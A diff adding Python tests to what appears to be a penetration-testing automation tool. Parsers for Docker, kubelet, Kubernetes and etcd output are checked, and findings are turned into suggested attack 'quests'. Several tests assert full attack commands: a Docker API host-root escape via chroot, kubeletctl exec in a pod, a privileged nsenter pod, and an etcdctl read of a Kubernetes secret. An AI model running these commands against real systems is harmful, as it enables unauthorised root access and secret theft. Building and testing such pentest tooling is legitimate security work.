@@ -119,3 +119,188 @@ def test_the_db_and_files_tools_use_their_parsers():
     assert reg.get("mongo-noauth").parser == "mongo"
     assert reg.get("rsync-list").parser == "rsync"
     assert reg.get("mongo-client").parser is None and reg.get("rsync-grab").parser is None
+
+
+# ── Docker (docker -H) ───────────────────────────────────────────────────────
+
+DOCKER_VERSION_EXPOSED = """\
+Client: Docker Engine - Community
+ Version:           24.0.7
+ API version:       1.43
+ OS/Arch:           linux/amd64
+
+Server: Docker Engine - Community
+ Engine:
+  Version:          24.0.7
+  API version:      1.43 (minimum version 1.12)
+  OS/Arch:           linux/amd64
+"""
+
+DOCKER_VERSION_DENIED = """\
+Client: Docker Engine - Community
+ Version:           24.0.7
+ OS/Arch:           linux/amd64
+
+Cannot connect to the Docker daemon at tcp://10.10.11.5:2375. Is the docker daemon running?
+"""
+
+DOCKER_PS = """\
+CONTAINER ID   IMAGE          COMMAND                  CREATED        STATUS                   PORTS                  NAMES
+3f2a1b2c3d4e   nginx:latest   "nginx -g 'daemon of…"   2 hours ago    Up 2 hours               0.0.0.0:80->80/tcp     web
+8b6e4f0a9c1d   redis:7        "docker-entrypoint.s…"   3 hours ago    Up 3 hours               6379/tcp               cache
+"""
+
+DOCKER_IMAGES = """\
+REPOSITORY   TAG       IMAGE ID       CREATED        SIZE
+nginx        latest    abcdef123456   2 weeks ago    142MB
+redis        7         123456abcdef   3 weeks ago    117MB
+"""
+
+
+def test_docker_version_shows_an_open_api_but_not_a_refused_one():
+    res = get_parser("docker")(None, DOCKER_VERSION_EXPOSED, _state())
+    assert res.findings[0].title == "API Docker exposée sans authentification"
+    assert not get_parser("docker")(None, DOCKER_VERSION_DENIED, _state()).findings
+
+
+def test_docker_ps_and_images_list_their_rows():
+    res = get_parser("docker")(None, DOCKER_PS, _state())
+    assert "web" in res.findings[0].detail and "cache" in res.findings[0].detail
+    res2 = get_parser("docker")(None, DOCKER_IMAGES, _state())
+    assert "nginx" in res2.findings[0].detail and "redis" in res2.findings[0].detail
+
+
+def test_docker_api_finding_becomes_a_root_shell_quest():
+    st = _state()
+    merge_results(st, findings=get_parser("docker")(None, DOCKER_VERSION_EXPOSED, st).findings)
+    q = next(q for q in quests.build(st)["quests"] if q["id"].startswith("enum:docker:"))
+    assert q["local"] is True
+    assert q["command"] == "docker -H tcp://10.10.11.5:2375 run -v /:/mnt --rm -it alpine chroot /mnt sh"
+
+
+# ── kubelet (kubeletctl) : tableaux go-pretty (box-drawing) ─────────────────
+
+KUBELET_RCE = """\
+          Node with pods vulnerable to RCE
+┌───┬─────────────┬──────────┬─────────────┬────────────┬─────┐
+│ # │   NODE IP   │   PODS   │  NAMESPACE  │ CONTAINERS │ RCE │
+│   │             │          │             │            │ RUN │
+├───┼─────────────┼──────────┼─────────────┼────────────┼─────┤
+│ 1 │ 10.10.11.5  │ webapp   │ default     │ web        │ +   │
+├───┼─────────────┼──────────┼─────────────┼────────────┼─────┤
+│ 2 │             │ internal │ kube-system │ sidecar    │ -   │
+└───┴─────────────┴──────────┴─────────────┴────────────┴─────┘
+"""
+
+KUBELET_PODS = """\
+          Pods from Kubelet
+┌───┬─────────┬─────────────┬────────────┐
+│ # │   POD   │  NAMESPACE  │ CONTAINERS │
+├───┼─────────┼─────────────┼────────────┤
+│ 1 │ webapp  │ default     │ web        │
+├───┼─────────┼─────────────┼────────────┤
+│ 2 │ sidecar │ kube-system │ proxy      │
+└───┴─────────┴─────────────┴────────────┘
+"""
+
+
+def test_kubelet_rce_scan_finds_the_vulnerable_container_only():
+    res = get_parser("kubelet")(None, KUBELET_RCE, _state())
+    assert len(res.findings) == 1
+    f = res.findings[0]
+    assert f.target == "default/webapp/web" and "web" in f.title and f.severity == "high"
+
+
+def test_kubelet_pods_without_rce_scan_are_a_lower_severity_finding():
+    res = get_parser("kubelet")(None, KUBELET_PODS, _state())
+    assert {f.target for f in res.findings} == {"default/webapp", "kube-system/sidecar"}
+    assert all(f.severity == "medium" for f in res.findings)
+
+
+def test_kubelet_rce_finding_becomes_an_exec_quest():
+    st = _state()
+    merge_results(st, findings=get_parser("kubelet")(None, KUBELET_RCE, st).findings)
+    q = next(q for q in quests.build(st)["quests"] if q["id"].startswith("enum:kubelet:"))
+    assert q["local"] is True
+    assert q["command"] == 'kubeletctl exec "id" -s 10.10.11.5 -p webapp -c web -n default -i'
+
+
+# ── API Kubernetes (kubectl) ─────────────────────────────────────────────────
+
+K8S_CANI_ADMIN = """\
+Resources                                       Non-Resource URLs   Resource Names   Verbs
+*.*                                              []                 []               [*]
+"""
+
+K8S_CANI_LIMITED = """\
+Resources                                       Non-Resource URLs   Resource Names   Verbs
+pods                                             []                 []               [get list watch]
+configmaps                                       []                 []               [get list]
+"""
+
+K8S_SECRETS = """\
+NAMESPACE     NAME                  TYPE                            DATA   AGE
+default       mysql-pass            Opaque                          1      10d
+kube-system   bootstrap-token-abc   bootstrap.kubernetes.io/token   6      30d
+"""
+
+K8S_PODS = """\
+NAMESPACE     NAME        READY   STATUS    RESTARTS   AGE   IP          NODE
+default       webapp-0    1/1     Running   0          2d    10.1.0.5    node1
+kube-system   coredns-1   1/1     Running   0          10d   10.1.0.2    node1
+"""
+
+
+def test_k8s_admin_rights_are_flagged_but_limited_ones_are_not():
+    res = get_parser("k8s")(None, K8S_CANI_ADMIN, _state())
+    assert res.findings and res.findings[0].target == "cani"
+    assert not get_parser("k8s")(None, K8S_CANI_LIMITED, _state()).findings
+
+
+def test_k8s_secrets_and_pods_tables_are_counted():
+    secrets = get_parser("k8s")(None, K8S_SECRETS, _state())
+    assert secrets.findings[0].target == "secrets" and "default/mysql-pass" in secrets.findings[0].detail
+    pods = get_parser("k8s")(None, K8S_PODS, _state())
+    assert pods.findings[0].target == "pods" and "webapp-0" in pods.findings[0].detail
+
+
+def test_k8s_admin_rights_become_a_privileged_pod_quest():
+    st = _state()
+    merge_results(st, findings=get_parser("k8s")(None, K8S_CANI_ADMIN, st).findings)
+    q = next(q for q in quests.build(st)["quests"] if q["id"].startswith("enum:k8s:cani:"))
+    assert q["local"] is True and "nsenter" in q["command"] and "hostPID" in q["command"]
+
+
+# ── etcd (etcdctl) ───────────────────────────────────────────────────────────
+
+ETCD_KEYS = """\
+/registry/secrets/default/mysql-pass
+/registry/pods/default/webapp-0
+/registry/services/endpoints/kube-system/kube-dns
+"""
+
+ETCD_DENIED = "Error: context deadline exceeded\n"
+
+
+def test_etcd_lists_keys_and_flags_secrets():
+    res = get_parser("etcd")(None, ETCD_KEYS, _state())
+    assert res.findings[0].title == "etcd exposé sans authentification : 3 clé(s)"
+    assert res.findings[0].target == "/registry/secrets/default/mysql-pass"
+    assert not get_parser("etcd")(None, ETCD_DENIED, _state()).findings
+
+
+def test_etcd_secret_key_becomes_a_get_quest():
+    st = _state()
+    merge_results(st, findings=get_parser("etcd")(None, ETCD_KEYS, st).findings)
+    q = next(q for q in quests.build(st)["quests"] if q["id"].startswith("enum:etcd:"))
+    assert q["local"] is True
+    assert q["command"] == ("etcdctl --endpoints=http://10.10.11.5:2379 get "
+                            "/registry/secrets/default/mysql-pass --print-value-only")
+
+
+def test_the_cluster_tools_use_their_parsers():
+    reg = load_registry()
+    assert reg.get("docker-api").parser == "docker"
+    assert reg.get("kubelet").parser == "kubelet"
+    assert reg.get("k8s-api").parser == "k8s"
+    assert reg.get("etcd").parser == "etcd"
